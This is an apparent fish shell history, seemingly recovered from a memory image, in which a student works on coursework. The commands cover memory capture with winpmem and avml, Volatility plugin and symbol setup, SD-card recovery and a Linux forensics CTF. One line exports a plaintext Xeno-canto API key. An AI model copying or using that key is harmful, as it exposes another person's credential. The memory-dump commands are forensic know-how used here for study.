+20336	fish	2026-10-21 23:09:13.000000 UTC	python3 utility.py	yaml	yes	0x7f0903a74825
+20336	fish	2026-10-23 14:01:15.000000 UTC	cd powerpoint/	yaml	yes	0x7f0903a7486c
+20336	fish	2026-10-23 14:03:09.000000 UTC	mv ../FormulaePhys2_update.pdf ./	yaml	yes	0x7f0903a748b0
+20336	fish	2026-10-23 14:03:14.000000 UTC	mv ../27_Magnetism.pptx ./	yaml	yes	0x7f0903a74920
+20336	fish	2026-10-23 14:03:19.000000 UTC	mv ../28_MagneticSources.pptx ./	yaml	yes	0x7f0903a74982
+20336	fish	2026-10-23 14:03:23.000000 UTC	mv ../29_Induction.pptx ./	yaml	yes	0x7f0903a749f0
+20336	fish	2026-10-23 14:03:38.000000 UTC	mv ../30_Inductance.pptx ./	yaml	yes	0x7f0903a74a52
+20336	fish	2026-10-25 15:00:39.000000 UTC	unzip Docker_creation.zip	yaml	yes	0x7f0903a74ab6
+20336	fish	2026-10-25 15:00:42.000000 UTC	cd Docker_creation/	yaml	yes	0x7f0903a74b0d
+20336	fish	2026-10-25 15:00:53.000000 UTC	unzip Memory_Forensics_Assignment.zip	yaml	yes	0x7f0903a74b5b
+20336	fish	2026-10-25 15:01:04.000000 UTC	cd reports/	yaml	yes	0x7f0903a74bca
+20336	fish	2026-10-25 15:01:46.000000 UTC	cd dumps/	yaml	yes	0x7f0903a74c08
+20336	fish	2026-10-25 15:01:57.000000 UTC	open WINDOWS11_MEMORY_CAPTURE_GUIDE.	yaml	yes	0x7f0903a74c42
+20336	fish	2026-10-25 15:02:01.000000 UTC	open WINDOWS11_MEMORY_CAPTURE_GUIDE.md	yaml	yes	0x7f0903a74c81
+20336	fish	2026-10-25 15:03:43.000000 UTC	sudo dnf install virtualbox	yaml	yes	0x7f0903a74cf3
+20336	fish	2026-10-25 15:05:47.000000 UTC	virutalbox	yaml	yes	0x7f0903a74d29
+20336	fish	2026-10-25 15:05:51.000000 UTC	virtualbox	yaml	yes	0x7f0903a74d4e
+20336	fish	2026-10-25 15:12:31.000000 UTC	dnf install akmod-VirtualBox kernel-devel-$(uname -r)	yaml	yes	0x7f0903a74d73
+20336	fish	2026-10-25 15:12:37.000000 UTC	sudo dnf install akmod-VirtualBox kernel-devel-$(uname -r)	yaml	yes	0x7f0903a74dc3
+20336	fish	2026-10-25 15:13:11.000000 UTC	sudo dnf install kernel-devel-$(uname -r)	yaml	yes	0x7f0903a74e18
+20336	fish	2026-10-25 15:13:22.000000 UTC	dnf install kernel-devel-$(uname -r)	yaml	yes	0x7f0903a74e5c
+20336	fish	2026-10-25 15:14:03.000000 UTC	akmods; systemctl restart vboxdrv.service	yaml	yes	0x7f0903a74e9b
+20336	fish	2026-10-25 15:16:33.000000 UTC	uname -r                       # your running kernel
+rpm -q kernel-devel kernel akmod-VirtualBox   # what's installed
+mokutil --sb-state             # Secure Boot enabled or not?
+dnf list --installed 'rpmfusion*' 2>/dev/null   # is RPM Fusion set up?	yaml	yes	0x7f0903a74edf
+20336	fish	2026-10-25 15:17:29.000000 UTC	sudo dnf install virt-manager
+sudo systemctl enable --now libvirtd
+virt-manager    # GUI: New VM -> point at your Windows 11 ISO	yaml	yes	0x7f0903a74ff7
+20336	fish	2026-10-25 16:04:22.000000 UTC	cd Repos/	yaml	yes	0x7f0903a75094
+20336	fish	2026-10-25 16:04:25.000000 UTC	cd rootview/	yaml	yes	0x7f0903a750ce
+20336	fish	2026-10-25 16:04:32.000000 UTC	make test	yaml	yes	0x7f0903a7510e
+20336	fish	2026-10-25 16:05:10.000000 UTC	fixtures	yaml	yes	0x7f0903a75132
+20336	fish	2026-10-25 16:06:03.000000 UTC	./build/test/test_ksym tests/fixtures/	yaml	yes	0x7f0903a75155
+20336	fish	2026-10-25 17:06:34.000000 UTC	mkdir ~/vmtools && cd ~/vmtools
+curl -L -o winpmem_mini_x64_rc2.exe \
+  https://github.com/Velocidex/WinPmem/releases/download/v4.0.rc1/winpmem_mini_x64_rc2.exe
+# make an ISO from that folder:
+xorrisofs -o ~/vmtools.iso -J -R ~/vmtools      # or: genisoimage -o ~/vmtools.iso -J -r ~/vmtools	yaml	yes	0x7f0903a751b5
+20336	fish	2026-10-25 17:19:02.000000 UTC	sudo systemctl start sshd	yaml	yes	0x7f0903a752f8
+20336	fish	2026-10-25 17:32:23.000000 UTC	podman build -t volatility-forensics .	yaml	yes	0x7f0903a7532c
+20336	fish	2026-10-25 17:33:33.000000 UTC	podman run --rm -it \
+  -v ~/Documents/winll.raw \
+  volatility-forensics	yaml	yes	0x7f0903a7537e
+20336	fish	2026-10-25 17:35:17.000000 UTC	podman run --rm -it \
+  -v ~/Documents/win11.raw \
+  volatility-forensics	yaml	yes	0x7f0903a753e6
+20336	fish	2026-10-25 17:36:22.000000 UTC	podman run --rm -it \
+  -v ~/Documents/win11.raw:/dumps:Z \
+  volatility-forensics	yaml	yes	0x7f0903a75473
+20336	fish	2026-10-25 17:36:50.000000 UTC	ls ~/Documents/	yaml	yes	0x7f0903a754e4
+20336	fish	2026-10-25 17:37:13.000000 UTC	podman run --rm -it \
+  -v ~/Documents/:/dumps:Z \
+  volatility-forensics	yaml	yes	0x7f0903a7552a
+20336	fish	2026-10-25 17:59:45.000000 UTC	cd dockerfile/	yaml	yes	0x7f0903a75592
+20336	fish	2026-10-25 18:00:53.000000 UTC	zip vol.zip ./ ~/Documents/win11.raw ~/Downloads/Report1_Docker_Results.docx.pdf ~/Downloads/Report2_Plugin_Analysis.docx.pdf	yaml	yes	0x7f0903a755d6
+20336	fish	2026-10-25 18:01:02.000000 UTC	zip vol.zip ./Dockerfile ~/Documents/win11.raw ~/Downloads/Report1_Docker_Results.docx.pdf ~/Downloads/Report2_Plugin_Analysis.docx.pdf	yaml	yes	0x7f0903a75701
+20336	fish	2026-10-25 18:06:54.000000 UTC	mv vol.zip ~/	yaml	yes	0x7f0903a75840
+20336	fish	2026-10-25 23:17:16.000000 UTC	ip br-af17b8109015 up	yaml	yes	0x7f0903a75888
+20336	fish	2026-10-25 23:17:22.000000 UTC	ip --help	yaml	yes	0x7f0903a758b8
+20336	fish	2026-10-25 23:17:44.000000 UTC	ip	yaml	yes	0x7f0903a758dc
+20336	fish	2026-10-25 23:19:16.000000 UTC	virt-manager	yaml	yes	0x7f0903a758f9
+20336	fish	2026-10-25 23:19:50.000000 UTC	uname -r	yaml	yes	0x7f0903a75920
+20336	fish	2026-10-25 23:21:01.000000 UTC	rfkill list	yaml	yes	0x7f0903a75943
+20336	fish	2026-10-25 23:21:07.000000 UTC	sudo systemctl restart NetworkManager	yaml	yes	0x7f0903a75969
+20336	fish	2026-10-25 23:21:25.000000 UTC	rfkill unblock all	yaml	yes	0x7f0903a759a9
+20336	fish	2026-10-25 23:21:33.000000 UTC	nmcli radio wifi on	yaml	yes	0x7f0903a759d6
+20336	fish	2026-10-25 23:21:41.000000 UTC	nmcli device status	yaml	yes	0x7f0903a75a04
+20336	fish	2026-10-25 23:21:46.000000 UTC	ip -c a	yaml	yes	0x7f0903a75a32
+20336	fish	2026-10-25 23:21:53.000000 UTC	ip link up	yaml	yes	0x7f0903a75a54
+20336	fish	2026-10-25 23:22:00.000000 UTC	ip link br-af17b8109015	yaml	yes	0x7f0903a75a79
+20336	fish	2026-10-25 23:22:03.000000 UTC	ip link br-af17b8109015 up	yaml	yes	0x7f0903a75aab
+20336	fish	2026-10-25 23:22:28.000000 UTC	reboot	yaml	yes	0x7f0903a75ae0
+20336	fish	2026-10-26 14:02:08.000000 UTC	sudo grubby --set-default /boot/vmlinuz-7.2.10-200.fc44.x86_64	yaml	yes	0x7f0903a75b01
+20336	fish	2026-10-26 14:02:22.000000 UTC	sudo grubby --default-kernel	yaml	yes	0x7f0903a75b8e
+20336	fish	2026-11-02 14:11:58.000000 UTC	cd algorthims/	yaml	yes	0x7f0903a75bc5
+20336	fish	2026-11-02 14:12:04.000000 UTC	mkdir hw5	yaml	yes	0x7f0903a75c09
+20336	fish	2026-11-02 14:12:07.000000 UTC	cd hw5	yaml	yes	0x7f0903a75c2d
+20336	fish	2026-11-02 14:12:20.000000 UTC	vim soccer-elimination.py	yaml	yes	0x7f0903a75c61
+20336	fish	2026-11-02 14:25:49.000000 UTC	mv ~/Downloads/matches300.* ./	yaml	yes	0x7f0903a75c95
+20336	fish	2026-11-02 14:25:56.000000 UTC	python3 soccer-elimination.py matches300.in	yaml	yes	0x7f0903a75ce0
+20336	fish	2026-11-02 14:30:07.000000 UTC	python3 soccer-elimination.py < matches300.in > matches300.out2	yaml	yes	0x7f0903a75d5f
+20336	fish	2026-11-02 14:30:13.000000 UTC	cat matches300.out2	yaml	yes	0x7f0903a75dde
+20336	fish	2026-11-02 14:30:23.000000 UTC	diff matches300.out2 matches300.out	yaml	yes	0x7f0903a75e2b
+20336	fish	2026-11-02 14:35:34.000000 UTC	vim README.txt	yaml	yes	0x7f0903a75e9d
+20336	fish	2026-11-05 14:50:48.000000 UTC	sudo dnf install adb	yaml	yes	0x7f0903a75ec6
+20336	fish	2026-11-05 14:57:21.000000 UTC	adb	yaml	yes	0x7f0903a75ef5
+20336	fish	2026-11-05 14:57:51.000000 UTC	adb devices	yaml	yes	0x7f0903a75f13
+20336	fish	2026-11-08 16:02:06.000000 UTC	hexdump IMG_2858.jpeg	yaml	yes	0x7f0903a75f39
+20336	fish	2026-11-08 16:02:11.000000 UTC	d	yaml	yes	0x7f0903a75f86
+20336	fish	2026-11-08 16:02:22.000000 UTC	hexdump IMG_2858.jpeg | head -20	yaml	yes	0x7f0903a75fa2
+20336	fish	2026-11-08 16:02:32.000000 UTC	binwalk IMG_2858.jpeg	yaml	yes	0x7f0903a75ffa
+20336	fish	2026-11-08 16:02:55.000000 UTC	strings IMG_2858.jpeg	yaml	yes	0x7f0903a76047
+20336	fish	2026-11-08 16:02:58.000000 UTC	strings IMG_2858.jpeg | head 2	yaml	yes	0x7f0903a76094
+20336	fish	2026-11-08 16:03:01.000000 UTC	strings IMG_2858.jpeg | head -20	yaml	yes	0x7f0903a760ea
+20336	fish	2026-11-08 16:05:14.000000 UTC	mkdir recovery	yaml	yes	0x7f0903a76142
+20336	fish	2026-11-08 16:05:15.000000 UTC	cd recovery/	yaml	yes	0x7f0903a7616b
+20336	fish	2026-11-08 16:05:59.000000 UTC	sudo dd if=/dev/sda of=~/ bs=4M conv=noerror,sync status=progress	yaml	yes	0x7f0903a761ab
+20336	fish	2026-11-08 16:06:22.000000 UTC	sudo umount /dev/sda	yaml	yes	0x7f0903a76207
+20336	fish	2026-11-08 16:06:27.000000 UTC	sudo umount /dev/sda1	yaml	yes	0x7f0903a7624e
+20336	fish	2026-11-08 16:07:14.000000 UTC	sudo dd if=/dev/sda of=~/sdcard.img bs=4M conv=noerror,sync status=progress	yaml	yes	0x7f0903a76297
+20336	fish	2026-11-08 16:07:30.000000 UTC	sudo ddrescue -d -r3 /dev/sdX sdcard.img sdcard.map	yaml	yes	0x7f0903a762fd
+20336	fish	2026-11-08 16:07:34.000000 UTC	ddrescue	yaml	yes	0x7f0903a7634b
+20336	fish	2026-11-08 16:29:37.000000 UTC	lsblk	yaml	yes	0x7f0903a7636e
+20336	fish	2026-11-08 16:29:50.000000 UTC	sudo ddrescue -d -r3 /dev/sda1 sdcard.img sdcard.map	yaml	yes	0x7f0903a7638e
+20336	fish	2026-11-08 19:10:07.000000 UTC	binwalk sdcard.img	yaml	yes	0x7f0903a763f6
+20336	fish	2026-11-08 19:10:37.000000 UTC	testdisk	yaml	yes	0x7f0903a7643d
+20336	fish	2026-11-08 19:11:00.000000 UTC	sudo testdisk	yaml	yes	0x7f0903a76460
+20336	fish	2026-11-08 19:13:30.000000 UTC	sudo testdisk sdcard.img	yaml	yes	0x7f0903a76488
+20336	fish	2026-11-08 19:15:10.000000 UTC	photorec	yaml	yes	0x7f0903a764d5
+20336	fish	2026-11-08 19:15:18.000000 UTC	photorec sdcard.img	yaml	yes	0x7f0903a764f8
+20336	fish	2026-11-08 19:20:15.000000 UTC	cd recup_dir.	yaml	yes	0x7f0903a76540
+20336	fish	2026-11-08 19:20:18.000000 UTC	ls -lh	yaml	yes	0x7f0903a76568
+20336	fish	2026-11-08 19:20:22.000000 UTC	cd recup_dir.1/	yaml	yes	0x7f0903a76589
+20336	fish	2026-11-10 14:46:08.000000 UTC	cd Dow	yaml	yes	0x7f0903a765cf
+20336	fish	2026-11-10 14:46:19.000000 UTC	mkdir lab	yaml	yes	0x7f0903a765f0
+20336	fish	2026-11-10 14:46:27.000000 UTC	mv ~/Downloads/AndroidMemoryForensics-Lab-2.0.zip ./	yaml	yes	0x7f0903a76614
+20336	fish	2026-11-10 14:46:29.000000 UTC	unzip AndroidMemoryForensics-Lab-2.0.zip	yaml	yes	0x7f0903a766aa
+20336	fish	2026-11-10 14:46:30.000000 UTC	;s	yaml	yes	0x7f0903a7671f
+20336	fish	2026-11-10 14:46:53.000000 UTC	docker compose up --build -d	yaml	yes	0x7f0903a7673c
+20336	fish	2026-11-10 14:58:49.000000 UTC	docker compose down	yaml	yes	0x7f0903a76773
+20336	fish	2026-11-10 14:59:00.000000 UTC	docker compose up	yaml	yes	0x7f0903a767a1
+20336	fish	2026-11-10 15:08:54.000000 UTC	sudo docker compose up	yaml	yes	0x7f0903a767cd
+20336	fish	2026-11-10 19:53:19.000000 UTC	cd braidenames/	yaml	yes	0x7f0903a767fe
+20336	fish	2026-11-10 19:53:30.000000 UTC	cd lab/	yaml	yes	0x7f0903a76844
+20336	fish	2026-11-10 19:53:38.000000 UTC	sudo docker rm	yaml	yes	0x7f0903a7687a
+20336	fish	2026-11-10 19:53:54.000000 UTC	sudo docker down	yaml	yes	0x7f0903a768a3
+20336	fish	2026-11-10 19:54:04.000000 UTC	cd AndroidMemoryForensics-Lab/	yaml	yes	0x7f0903a768ce
+20336	fish	2026-11-10 19:54:06.000000 UTC	sudo docker rm ./	yaml	yes	0x7f0903a76932
+20336	fish	2026-11-10 19:54:09.000000 UTC	sudo docker compose down	yaml	yes	0x7f0903a76970
+20336	fish	2026-11-10 19:54:16.000000 UTC	docker ps	yaml	yes	0x7f0903a769a3
+20336	fish	2026-11-11 20:02:08.000000 UTC	mv 15_MechanicalWaves.pptx powerpoint/	yaml	yes	0x7f0903a769c7
+20336	fish	2026-11-13 20:55:18.000000 UTC	sudo dnf instal uxplay	yaml	yes	0x7f0903a76a41
+20336	fish	2026-11-13 20:55:25.000000 UTC	sudo dnf install uxplay	yaml	yes	0x7f0903a76a72
+20336	fish	2026-11-13 20:55:51.000000 UTC	uxplay	yaml	yes	0x7f0903a76aa4
+20336	fish	2026-11-16 17:57:02.000000 UTC	cd Projects/	yaml	yes	0x7f0903a76ac5
+20336	fish	2026-11-16 17:57:21.000000 UTC	rm -rf ~/john/	yaml	yes	0x7f0903a76b05
+20336	fish	2026-11-16 17:57:45.000000 UTC	git add	yaml	yes	0x7f0903a76b45
+20336	fish	2026-11-16 17:59:57.000000 UTC	git remote add origin https://github.com/braidena/BirdMatch.git	yaml	yes	0x7f0903a76b67
+20336	fish	2026-11-16 18:04:01.000000 UTC	cd forensics-assignment/	yaml	yes	0x7f0903a76bc1
+20336	fish	2026-11-16 18:04:29.000000 UTC	unzip linux_fish_plugin.zip	yaml	yes	0x7f0903a76c19
+20336	fish	2026-11-16 18:04:31.000000 UTC	li	yaml	yes	0x7f0903a76c74
+20336	fish	2026-11-16 18:05:45.000000 UTC	git init -b main	yaml	yes	0x7f0903a76c91
+20336	fish	2026-11-16 18:05:53.000000 UTC	git commit -m "initialized repo"	yaml	yes	0x7f0903a76cbc
+20336	fish	2026-11-16 18:06:08.000000 UTC	git remote add origin https://github.com/braidena/vol3-fish-terminal-read.git	yaml	yes	0x7f0903a76cf7
+20336	fish	2026-11-25 19:58:07.000000 UTC	cd data/	yaml	yes	0x7f0903a76d5f
+20336	fish	2026-11-25 19:58:09.000000 UTC	cd raw_audio/	yaml	yes	0x7f0903a76d97
+20336	fish	2026-11-25 19:58:13.000000 UTC	cd Cardinalis_cardinalis/	yaml	yes	0x7f0903a76dd9
+20336	fish	2026-11-25 19:58:17.000000 UTC	open XC54010.mp3	yaml	yes	0x7f0903a76e33
+20336	fish	2026-11-25 20:01:40.000000 UTC	vim species.txt	yaml	yes	0x7f0903a76e79
+20336	fish	2026-11-25 20:02:41.000000 UTC	export XC_API_KEY="2bf80dca1d41fc9b7bfef9f936b44639a227f794"	yaml	yes	0x7f0903a76ebe
+20336	fish	2026-11-25 20:02:42.000000 UTC	python fetch_xeno_canto.py --species-file species.txt --per-species 60 --type song --clean-only --out ../data/raw_audio_songs	yaml	yes	0x7f0903a76f15
+20336	fish	2026-11-26 16:06:30.000000 UTC	claude --teleport	yaml	yes	0x7f0903a76fe2
+20336	fish	2026-11-26 16:10:13.000000 UTC	mv ~/Downloads/CLAUDE.md ./	yaml	yes	0x7f0903a7700e
+20336	fish	2026-11-26 22:11:22.000000 UTC	mv ~/Downloads/Homework\ Latex\ Template.tar.gz ./	yaml	yes	0x7f0903a77072
+20336	fish	2026-11-26 22:11:28.000000 UTC	mv ~/Downloads/Term\ Project.pdf ./	yaml	yes	0x7f0903a77108
+20336	fish	2026-11-26 22:34:09.000000 UTC	python3 demo.py	yaml	yes	0x7f0903a7717e
+20336	fish	2026-11-26 22:35:52.000000 UTC	source ../.venv/bin/activate.fish	yaml	yes	0x7f0903a771bf
+20336	fish	2026-11-27 00:50:06.000000 UTC	python fish.py	yaml	yes	0x7f0903a77225
+20336	fish	2026-11-27 00:50:08.000000 UTC	cat fish.py	yaml	yes	0x7f0903a77265
+20336	fish	2026-11-27 00:52:42.000000 UTC	mkdir -p ~/vol-plugins/linux
+cp fish.py ~/vol-plugins/linux/
+vol -p ~/vol-plugins -h | grep fish     # should list linux.fish.Fish	yaml	yes	0x7f0903a772a2
+20336	fish	2026-11-27 00:53:13.000000 UTC	cat ~/vol-plugins/linux/	yaml	yes	0x7f0903a77358
+20336	fish	2026-11-27 00:53:15.000000 UTC	cat ~/vol-plugins/linux/fish.py	yaml	yes	0x7f0903a773af
+20336	fish	2026-11-27 00:54:11.000000 UTC	head -1 ~/.local/bin/vol        # which Python the vol command	yaml	yes	0x7f0903a77414
+20336	fish	2026-11-27 00:54:13.000000 UTC	head -1 ~/.local/bin/vol        # which Python the vol command uses
+ls ~/.local/lib/                # which python3.X folders have packages	yaml	yes	0x7f0903a7748d
+20336	fish	2026-11-27 00:54:28.000000 UTC	rm ~/.local/bin/vol             # remove the broken command
+python3 -m venv ~/vol-env
+source ~/vol-env/bin/activate.fish
+pip install volatility3
+vol -p ~/vol-plugins -h | grep fish	yaml	yes	0x7f0903a77568
+20336	fish	2026-11-27 00:55:29.000000 UTC	cat /sys/kernel/security/lockdown    # if [confidentiality] is selected, AVML can't read memory
+# Download the "avml" binary from github.com/microsoft/avml/releases, then:
+chmod +x avml
+sudo ./avml ~/fedora-mem.lime	yaml	yes	0x7f0903a7766f
+20336	fish	2026-11-27 00:58:20.000000 UTC	mv ~/Downloads/avml ./	yaml	yes	0x7f0903a77791
+20336	fish	2026-11-27 00:58:30.000000 UTC	chmod +x avml	yaml	yes	0x7f0903a777eb
+20336	fish	2026-11-27 00:58:34.000000 UTC	sudo ./avml ~/fedora-mem.lime	yaml	yes	0x7f0903a77827
+20336	fish	2026-11-27 00:59:51.000000 UTC	sudo ./avml capture ~/fedora-mem.lime	yaml	yes	0x7f0903a77875
+20336	fish	2026-11-27 01:00:12.000000 UTC	sudo ./avml aquire ~/fedora-mem.lime	yaml	yes	0x7f0903a778cb
+20336	fish	2026-11-27 01:00:16.000000 UTC	sudo ./avml acquire ~/fedora-mem.lime	yaml	yes	0x7f0903a77920
+20336	fish	2026-11-27 01:03:05.000000 UTC	uname -r                                          # note this version
+sudo dnf install dnf-plugins-core golang git
+sudo dnf debuginfo-install kernel-$(uname -r)	yaml	yes	0x7f0903a77976
+20336	fish	2026-11-27 01:07:46.000000 UTC	git clone https://github.com/volatilityfoundation/dwarf2json
+cd dwarf2json && go build
+./dwarf2json linux --elf /usr/lib/debug/lib/modules/$(uname -r)/vmlinux \
+   --system-map /boot/System.map-$(uname -r) > fedora-$(uname -r).json	yaml	yes	0x7f0903a77a33
+20336	fish	2026-11-27 01:09:17.000000 UTC	./dwarf2json linux --elf /usr/lib/debug/lib/modules/$(uname -r)/vmlinux \
+   --system-map /boot/System.map-$(uname -r) > fedora-$(uname -r).json	yaml	yes	0x7f0903a77b39
+20336	fish	2026-11-27 01:10:26.000000 UTC	mv fedora-7.3.4-300.fc45.x86_64.json ~/vol-plugins/linux/	yaml	yes	0x7f0903a77be6
+20336	fish	2026-11-27 01:11:45.000000 UTC	mkdir -p ~/vol-symbols/linux
+mv ~/vol-plugins/linux/fedora-7.3.4-300.fc45.x86_64.json ~/vol-symbols/linux/
+ls -lh ~/vol-symbols/linux/      # should be tens of MB; if it's 0 bytes the build failed	yaml	yes	0x7f0903a77c86
+20336	fish	2026-11-27 01:12:08.000000 UTC	# Check that the symbols work first; you should see a list of processes including fish
+vol -f fedora.elf -s ~/vol-symbols linux.pslist | grep fish
+
+# Then run the plugin
+vol -f fedora.elf -s ~/vol-symbols -p ~/vol-plugins linux.fish	yaml	yes	0x7f0903a77dac
+20336	fish	2026-11-27 01:12:39.000000 UTC	./avml --help	yaml	yes	0x7f0903a77ed0
+20336	fish	2026-11-27 01:13:11.000000 UTC	sudo ./avml acquire ~/fedora-mem.lime
+sudo chown $USER ~/fedora-mem.lime
+ls -lh ~/fedora-mem.lime          # should be roughly the size of your RAM	yaml	yes	0x7f0903a77ef8
+20336	fish	2026-11-28 00:57:18.000000 UTC	sl	yaml	yes	0x7f0903a78006
+20336	fish	2026-11-28 01:04:22.000000 UTC	git commit -m "Final commit"	yaml	yes	0x7f0903a78023
+20336	fish	2026-11-29 20:37:04.000000 UTC	git add .	yaml	yes	0x7f0903a7805a
+20336	fish	2026-11-29 20:37:11.000000 UTC	git commit -m "Updated code"	yaml	yes	0x7f0903a7808f
+20336	fish	2026-11-29 20:37:13.000000 UTC	git push -u origin main	yaml	yes	0x7f0903a780c6
+20336	fish	2026-11-29 23:08:28.000000 UTC	mkdir ForensicsCTFChal	yaml	yes	0x7f0903a780f8
+20336	fish	2026-11-29 23:08:29.000000 UTC	cd forensics	yaml	yes	0x7f0903a78129
+20336	fish	2026-11-30 16:22:18.000000 UTC	cp ~/Downloads/BirdMatch_presentation.pptx ./	yaml	yes	0x7f0903a78169
+20336	fish	2026-11-30 17:08:08.000000 UTC	git clonegit@github.com:cryptd3x/CSE-2410---Python-based-Poker-Simulation-and-Game.git	yaml	yes	0x7f0903a781f1
+20336	fish	2026-11-30 17:08:12.000000 UTC	git clone git@github.com:cryptd3x/CSE-2410---Python-based-Poker-Simulation-and-Game.git	yaml	yes	0x7f0903a78262
+20336	fish	2026-11-30 17:08:17.000000 UTC	cd CSE-2410---Python-based-Poker-Simulation-and-Game/	yaml	yes	0x7f0903a782d4
+20336	fish	2026-11-30 17:08:24.000000 UTC	python3 pokergame2.py	yaml	yes	0x7f0903a78366
+20336	fish	2026-11-30 17:08:55.000000 UTC	sudo dnf install pygame	yaml	yes	0x7f0903a783b3
+20336	fish	2026-11-30 17:09:20.000000 UTC	pip install pygame	yaml	yes	0x7f0903a783e5
+20336	fish	2026-11-30 17:09:40.000000 UTC	sudo dnf install python3-pygame	yaml	yes	0x7f0903a78412
+20336	fish	2026-11-30 17:09:52.000000 UTC	python3 pygametest.py	yaml	yes	0x7f0903a7844c
+20336	fish	2026-11-30 18:02:30.000000 UTC	rm -rf CSE-2410---Python-based-Poker-Simulation-and-Game/	yaml	yes	0x7f0903a78499
+20336	fish	2026-11-30 20:57:41.000000 UTC	rm BirdMatch_presentation.pptx	yaml	yes	0x7f0903a7852f
+20336	fish	2026-11-30 21:02:06.000000 UTC	open CTF-Overview-Slide.html	yaml	yes	0x7f0903a78593
+20336	fish	2026-11-30 21:02:12.000000 UTC	open CTF-Overview-Slide.pptx	yaml	yes	0x7f0903a785f1
+20336	fish	2026-11-30 21:03:17.000000 UTC	cd s	yaml	yes	0x7f0903a7864f
+20336	fish	2026-11-30 21:03:41.000000 UTC	open WRITEUP.md	yaml	yes	0x7f0903a7866e
+20336	fish	2026-12-01 01:20:33.000000 UTC	strings fin-ws07.mem.zst	yaml	yes	0x7f0903a786b2
+20336	fish	2026-12-01 01:20:42.000000 UTC	strings fin-ws07.mem.zst | grep ==	yaml	yes	0x7f0903a78705
+20336	fish	2026-12-01 01:21:10.000000 UTC	volatility	yaml	yes	0x7f0903a78762
+20336	fish	2026-12-01 01:21:13.000000 UTC	vo	yaml	yes	0x7f0903a78787
+20336	fish	2026-12-01 01:21:19.000000 UTC	volitility3	yaml	yes	0x7f0903a787a4
+20336	fish	2026-12-01 01:21:25.000000 UTC	volatility3	yaml	yes	0x7f0903a787ca
+20336	fish	2026-12-01 01:22:16.000000 UTC	volshell	yaml	yes	0x7f0903a787f0
+20336	fish	2026-12-01 01:22:48.000000 UTC	vol3	yaml	yes	0x7f0903a78813
+20336	fish	2026-12-01 01:23:46.000000 UTC	bash	yaml	yes	0x7f0903a78832
+20336	fish	2026-12-01 01:23:53.000000 UTC	vol	yaml	yes	0x7f0903a78851
+20336	fish	2026-12-01 01:24:12.000000 UTC	sudo dnf install vol	yaml	yes	0x7f0903a7886f
+20336	fish	2026-12-01 01:24:24.000000 UTC	sudo dnf install volatility	yaml	yes	0x7f0903a7889e
+20336	fish	2026-12-01 01:24:27.000000 UTC	sudo dnf install volatility3	yaml	yes	0x7f0903a788d4
+20336	fish	2026-12-01 01:24:38.000000 UTC	sudo dnf install python3-volatility	yaml	yes	0x7f0903a7890b
+20336	fish	2026-12-01 01:24:53.000000 UTC	ls -la	yaml	yes	0x7f0903a78949
+20336	fish	2026-12-01 01:25:05.000000 UTC	cat solve.py	yaml	yes	0x7f0903a7896a
+20336	fish	2026-12-01 01:25:15.000000 UTC	python3 solve.py	yaml	yes	0x7f0903a789a9
+20336	fish	2026-12-01 01:26:20.000000 UTC	source /home/braidenames/Downloads/ForensicsCTFChal/work/venv/bin/activate	yaml	yes	0x7f0903a789ec
+20336	fish	2026-12-01 01:26:38.000000 UTC	source venv/bin/activate	yaml	yes	0x7f0903a78aa4
+20336	fish	2026-12-01 01:27:53.000000 UTC	vol -f fin-ws07.mem.zst linux.pstre	yaml	yes	0x7f0903a78af8
+20336	fish	2026-12-01 01:27:56.000000 UTC	vol -f fin-ws07.mem.zst linux.pstree	yaml	yes	0x7f0903a78b56
+20336	fish	2026-12-01 01:28:27.000000 UTC	vol -f ~/fedora-mem.lime -s ~/vol-symbols linux.pslist | grep fish
+vol -f ~/fedora-mem.lime -s ~/vol-symbols -p	yaml	yes	0x7f0903a78bb5
+20336	fish	2026-12-01 01:28:51.000000 UTC	vol -f fin-ws07.mem.zst -s symbols/fedora-7.2.11-300.fc45.x86_64.json.xz	yaml	yes	0x7f0903a78ca1
+20336	fish	2026-12-01 01:28:58.000000 UTC	vol -f fin-ws07.mem.zst -s symbols/fedora-7.2.11-300.fc45.x86_64.json.xz linux.pstre	yaml	yes	0x7f0903a78d58
+20336	fish	2026-12-01 01:29:00.000000 UTC	vol -f fin-ws07.mem.zst -s symbols/fedora-7.2.11-300.fc45.x86_64.json.xz linux.pstree	yaml	yes	0x7f0903a78e1b
+20336	fish	2026-12-01 01:29:38.000000 UTC	unzstd fin-ws07.mem.zst	yaml	yes	0x7f0903a78edf
+20336	fish	2026-12-01 01:29:50.000000 UTC	vol -f fin-ws07.mem -s symbols/fedora-7.2.11-300.fc45.x86_64.json.xz linux.pstree	yaml	yes	0x7f0903a78f31
+20336	fish	2026-12-01 01:30:11.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.pstree	yaml	yes	0x7f0903a78fed
+20336	fish	2026-12-01 01:31:08.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.sockstat	yaml	yes	0x7f0903a7905f
+20336	fish	2026-12-01 01:31:41.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.pstree | grep dbus	yaml	yes	0x7f0903a790d3
+20336	fish	2026-12-01 01:33:42.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.pstree | grep 203.0	yaml	yes	0x7f0903a79151
+20336	fish	2026-12-01 01:34:15.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.sockstat.Sockstat	yaml	yes	0x7f0903a791d0
+20336	fish	2026-12-01 14:27:28.000000 UTC	cd challenge/	yaml	yes	0x7f0903a7924d
+20336	fish	2026-12-01 14:37:20.000000 UTC	cd .	yaml	yes	0x7f0903a7928f
+20336	fish	2026-12-01 14:37:24.000000 UTC	cd work/	yaml	yes	0x7f0903a792bf
+20336	fish	2026-12-01 14:37:34.000000 UTC	cd bin/	yaml	yes	0x7f0903a792f7
+20336	fish	2026-12-01 14:37:41.000000 UTC	cat dbus-sessiond	yaml	yes	0x7f0903a7932d
+20336	fish	2026-12-01 14:37:49.000000 UTC	cat c2.log	yaml	yes	0x7f0903a79376
+20336	fish	2026-12-01 14:42:04.000000 UTC	cat DESCRIPTION.md	yaml	yes	0x7f0903a793b1
+20336	fish	2026-12-01 15:24:36.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.pslist	yaml	yes	0x7f0903a793fc
+20336	fish	2026-12-01 15:24:50.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.pslist | grep dbus	yaml	yes	0x7f0903a7946e
+20336	fish	2026-12-01 15:25:22.000000 UTC	vol -f fin-ws07.mem -s symbols/ linux.sockstat.Sockstat | grep ESTABLISHED	yaml	yes	0x7f0903a794ec
